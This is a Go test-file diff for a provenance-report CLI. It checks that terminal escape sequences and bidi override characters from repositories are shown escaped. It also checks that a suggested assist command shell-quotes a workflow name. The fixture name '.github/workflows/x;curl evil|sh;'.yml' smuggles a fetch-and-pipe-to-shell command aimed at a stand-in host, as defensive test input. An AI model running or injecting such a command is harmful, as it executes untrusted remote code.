@@ -153,6 +153,7 @@ func TestProvenanceReportEscapesRepositoryControlledText(t *testing.T) {
 				Step: "line\nbreak", Command: "npm publish \x1b[31m",
 			},
 			{Workflow: "w.yml", Job: "j", State: provenance.StateReview, Detail: "detail\x1b[0m"},
+			{Workflow: "w.yml", Job: "j", State: provenance.StateReview, Publisher: "vendor/\x9b31mpublish\u202e@v1"},
 		},
 	})
 	for _, raw := range []string{"\x1b", "\x07", "\x9b", "\u202e", "line\nbreak"} {
@@ -160,7 +161,7 @@ func TestProvenanceReportEscapesRepositoryControlledText(t *testing.T) {
 			t.Fatalf("raw control %q reached the terminal: %q", raw, text)
 		}
 	}
-	for _, visible := range []string{`\x1b]8;;https://example.invalid\x07`, `ship\x1b[2J`, `line\x0abreak`, `detail\x1b[0m`, `x\x1b[2J.yml`} {
+	for _, visible := range []string{`\x1b]8;;https://example.invalid\x07`, `ship\x1b[2J`, `line\x0abreak`, `detail\x1b[0m`, `x\x1b[2J.yml`, `vendor/\x9b31mpublish\u202e@v1`} {
 		if !strings.Contains(text, visible) {
 			t.Fatalf("missing visible escape %q: %s", visible, text)
 		}
@@ -170,16 +171,70 @@ func TestProvenanceReportEscapesRepositoryControlledText(t *testing.T) {
 	}
 }
 
-func TestAssistCommandQuotesRepositoryControlledArguments(t *testing.T) {
-	text := renderProvenance(t, Streams{}, ProvenanceReport{
-		Scan: provenance.WorkflowScan{SHA: "e"},
-		Findings: []provenance.ConfigurationFinding{{
-			Workflow: ".github/workflows/x;curl evil|sh;'.yml", Job: "push", State: provenance.StateMissing,
-			Kind: provenance.KindOCI, Publisher: "docker/build-push-action@v6",
-		}},
+func TestAssistCommandIsOfferedOnlyWhereAssistAcceptsTheJob(t *testing.T) {
+	const file = ".github/workflows/x;curl evil|sh;'.yml"
+	accepted := []byte(`permissions:
+  contents: read
+jobs:
+  push:
+    steps:
+      - id: build
+        uses: docker/build-push-action@v6
+        with:
+          push: true
+          tags: ghcr.io/o/r:latest
+`)
+	const quoted = `provenance assist --repo o/r --workflow '.github/workflows/x;curl evil|sh;'\''.yml' --job push --consent`
+	tests := []struct {
+		name, host, want string
+		source           []byte
+	}{
+		{"github.com", "github.com", "\n      gh secure " + quoted + "\n", accepted},
+		{"other hosts set GH_HOST", "ghe.example.com", "\n      GH_HOST=ghe.example.com gh secure " + quoted + "\n", accepted},
+		{"no explicit permissions", "github.com", "", accepted[len("permissions:\n  contents: read\n"):]},
+		{"source unavailable", "github.com", "", nil},
+	}
+	for _, tt := range tests {
+		t.Run(tt.name, func(t *testing.T) {
+			sources := map[string][]byte{}
+			if tt.source != nil {
+				sources[file] = tt.source
+			}
+			text := renderProvenance(t, Streams{}, ProvenanceReport{
+				Target: repository.Target{Host: tt.host, Owner: "o", Name: "r"},
+				Scan:   provenance.WorkflowScan{SHA: strings.Repeat("e", 40), Sources: sources},
+				Findings: []provenance.ConfigurationFinding{{
+					Workflow: file, Job: "push", State: provenance.StateMissing,
+					Kind: provenance.KindOCI, Publisher: "docker/build-push-action@v6", StepID: "build",
+				}},
+			})
+			if tt.want == "" && strings.Contains(text, "provenance assist") || !strings.Contains(text, tt.want) {
+				t.Fatalf("assist offer, want %q:\n%s", tt.want, text)
+			}
+		})
+	}
+}
+
+func TestProvenanceCommandsNameEnterpriseHosts(t *testing.T) {
+	findings := []provenance.ConfigurationFinding{
+		{Workflow: ".github/workflows/release.yml", Job: "release", State: provenance.StateMissing, Kind: provenance.KindRelease},
+		{Workflow: ".github/workflows/ci.yml", Job: "test", Command: "pytest", State: provenance.StateReview, Unrecognized: true},
+	}
+	scan := provenance.WorkflowScan{SHA: strings.Repeat("a", 40)}
+	enterprise := renderProvenance(t, Streams{}, ProvenanceReport{
+		Target: repository.Target{Host: "ghe.example.com", Owner: "o", Name: "r"}, Scan: scan, Findings: findings,
 	})
-	want := `--workflow '.github/workflows/x;curl evil|sh;'\''.yml' --job push --consent`
-	if !strings.Contains(text, want) {
-		t.Fatalf("assist command lacks %q:\n%s", want, text)
+	for _, want := range []string{
+		"Build provenance for ghe.example.com/o/r",
+		"GH_HOST=ghe.example.com gh secure provenance --details --repo o/r",
+		"--repo o/r --hostname ghe.example.com",
+	} {
+		if !strings.Contains(enterprise, want) {
+			t.Fatalf("missing %q:\n%s", want, enterprise)
+		}
+	}
+	dotcom := renderProvenance(t, Streams{}, ProvenanceReport{Scan: scan, Findings: findings})
+	if strings.Contains(dotcom, "GH_HOST") || strings.Contains(dotcom, "--hostname") || strings.Contains(dotcom, "github.com/o/r (") {
+		t.Fatalf("github.com output should not name the host:\n%s", dotcom)
 	}
 }
